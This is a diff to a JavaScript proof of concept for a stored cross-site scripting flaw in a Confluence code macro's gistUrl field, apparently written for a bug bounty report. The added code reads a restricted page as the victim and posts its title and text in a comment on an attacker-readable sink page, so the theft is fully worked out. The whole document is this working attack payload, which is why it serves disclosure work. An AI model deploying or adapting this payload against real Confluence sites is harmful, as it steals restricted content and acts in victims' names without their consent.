@@ -1,7 +1,9 @@
 /* H-01 P2 visual PoC: stored XSS in Better Code Macro (`gistUrl`).
-   Benign: renders a visible banner + the viewer's identity + one read-only
-   product GET on the restricted page. No writes, no exfiltration. */
+   Benign: visible banner, viewer identity, one read-only product GET on the
+   restricted page, then one comment written as the victim into an
+   attacker-readable sink page (no external exfiltration). */
 (function () {
+  var SINK_ID = 1152628;
   var host = document.getElementById('gist-container') || document.body;
   host.innerHTML = '';
 
@@ -42,9 +44,14 @@
     box.appendChild(h);
   }
 
+  function esc(s) {
+    return String(s).replace(/[&<>"']/g, function (c) {
+      return { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c];
+    });
+  }
+
   line('script', 'alarm.js loaded from the stored gistUrl');
   line('document.domain', document.domain);
-  line('location.href', location.href.slice(0, 120));
 
   try { alert('STORED XSS - ' + document.domain); line('alert()', 'shown'); }
   catch (e) { line('alert()', 'blocked: ' + String(e).slice(0, 80)); }
@@ -54,6 +61,8 @@
     line('bridge', 'missing');
     return;
   }
+
+  var stolen = { title: '', text: '' };
 
   bridge.callBridge('getContext').then(function (ctx) {
     big('Executed as ' + ctx.accountId);
@@ -65,15 +74,34 @@
     });
   }).then(function (r) {
     big('restricted page GET: ' + r.status);
-    var title = '(none)', snippet = '';
     try {
       var j = JSON.parse(r.body);
-      title = j.title || '(no title)';
+      stolen.title = j.title || '';
       var html = (j.body && j.body.view && j.body.view.value) || '';
-      snippet = html.replace(/<[^>]+>/g, ' ').replace(/\s+/g, ' ').trim().slice(0, 160);
+      stolen.text = html.replace(/<[^>]+>/g, ' ').replace(/\s+/g, ' ').trim();
     } catch (e) {}
-    line('page title', title);
-    if (snippet) line('page text', snippet);
+    line('page title', stolen.title || '(none)');
+    if (stolen.text) line('page text', stolen.text.slice(0, 160));
+    if (r.status !== 200 || !stolen.text) return;
+    var comment = '<p>[BCM-PoC exfil] stolen from restricted page as this viewer:</p>' +
+      '<p>title: ' + esc(stolen.title) + '</p>' +
+      '<p>text: ' + esc(stolen.text.slice(0, 300)) + '</p>';
+    return bridge.callBridge('fetchProduct', {
+      product: 'confluence',
+      restPath: '/wiki/rest/api/content/' + SINK_ID + '/child/comment',
+      fetchRequestInit: {
+        method: 'POST',
+        headers: [['Accept', 'application/json'], ['Content-Type', 'application/json']],
+        body: JSON.stringify({
+          type: 'comment',
+          container: { id: String(SINK_ID), type: 'page' },
+          body: { storage: { value: comment, representation: 'storage' } }
+        })
+      }
+    }).then(function (w) {
+      big('exfil comment POST: ' + w.status);
+      line('sink page', 'https://bugbounty-test-ladinxc.atlassian.net/wiki/pages/viewpage.action?pageId=' + SINK_ID);
+    });
   }).catch(function (e) {
     line('error', String(e).slice(0, 200));
   });
